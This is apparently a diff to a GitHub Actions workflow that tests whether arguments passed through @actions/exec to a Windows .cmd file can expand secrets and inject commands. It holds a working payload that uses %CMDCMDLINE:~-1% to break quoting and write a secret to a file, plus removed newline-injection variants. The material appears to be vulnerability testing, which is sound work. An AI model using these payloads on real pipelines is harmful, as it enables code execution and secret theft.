@@ -12,6 +12,7 @@ jobs:
         run: |
           npm init -y | Out-Null
           npm install "@actions/exec@3.0.0" --no-fund --no-audit | Out-Null
+          node --version
       - name: write evil.cmd and test.mjs
         shell: pwsh
         run: |
@@ -22,31 +23,29 @@ jobs:
           import path from 'node:path';
           const shim = path.resolve('evil.cmd');
           const SECRET = 'S3cr3t-T0ken-12345';
-          async function run(tag, arg) {
-            for (const f of ['received.txt','pwned.txt','pwned2.txt','pwned3.txt']) fs.rmSync(f, { force: true });
-            try { await exec(shim, [arg]); } catch (e) { console.log(tag + ' threw: ' + e.message); }
-            const got = fs.existsSync('received.txt') ? fs.readFileSync('received.txt','utf8').trim().split(SECRET).join('<SECRET>') : '(none)';
-            console.log('[' + tag + '] arg=' + JSON.stringify(arg));
-            console.log('[' + tag + '] received: ' + got);
-            for (const f of ['pwned.txt','pwned2.txt','pwned3.txt']) if (fs.existsSync(f)) console.log('[' + tag + '] MARKER ' + f + ' CREATED - RCE CONFIRMED');
-            console.log('[' + tag + '] ---');
+          // T1: secret expansion into batch argv
+          await exec(shim, ['%MY_SECRET%']);
+          const t1 = fs.readFileSync('received.txt','utf8').trim();
+          console.log('[T1] received: ' + t1.split(SECRET).join('<SECRET>'));
+          console.log('[T1] VERDICT expansion: ' + (t1.includes(SECRET) ? 'CONFIRMED' : 'no'));
+          // T3: %CMDCMDLINE:~-1% quote-break -> command injection
+          const payload = '%CMDCMDLINE:~-1%&echo PWNED2-%MY_SECRET%>pwned2.txt&rem%CMDCMDLINE:~-1%';
+          await exec(shim, [payload]);
+          console.log('[T3] pwned2.txt exists: ' + fs.existsSync('pwned2.txt'));
+          if (fs.existsSync('pwned2.txt')) {
+            const c = fs.readFileSync('pwned2.txt','utf8').trim();
+            console.log('[T3] pwned2.txt content: ' + c.split(SECRET).join('<SECRET>'));
+            console.log('[T3] VERDICT rce: CONFIRMED, secret-in-rce-context: ' + c.includes(SECRET));
           }
-          // T1 baseline: % expansion
-          await run('T1-expansion', '%MY_SECRET%');
-          // T2: no-space newline arg (quoting not triggered -> raw newline into cmd line?)
-          await run('T2-nospace-newline', 'x\necho PWNED>pwned.txt');
-          // T3: %CMDCMDLINE:~-1% materializes a quote to break quoting, then inject
-          await run('T3-cmdcmdline', '%CMDCMDLINE:~-1%&echo PWNED2>pwned2.txt&rem%CMDCMDLINE:~-1%');
-          // T4: newline + % expansion combined, no space first token
-          await run('T4-newline-nospace2', 'safe\necho%MY_SECRET%>pwned3.txt');
+          console.log('[done] cwd listing: ' + fs.readdirSync('.').join(','));
           '@
           [IO.File]::WriteAllText("$PWD\test.mjs", $js)
       - name: run tests
         shell: pwsh
         run: node test.mjs
-      - name: final verdict
+      - name: corroborate in pwsh
         if: always()
         shell: pwsh
         run: |
-          $m = @('pwned.txt','pwned2.txt','pwned3.txt') | Where-Object { Test-Path $_ }
-          if ($m) { "FINAL: RCE CONFIRMED via " + ($m -join ', ') } else { "FINAL: no RCE marker (expansion-only)" }
+          Get-ChildItem | Select-Object Name | Format-Table -HideTableHeaders
+          if (Test-Path pwned2.txt) { "PWSH-CORROBORATION: pwned2.txt exists, content: " + (Get-Content pwned2.txt -Raw) } else { "PWSH-CORROBORATION: pwned2.txt absent" }
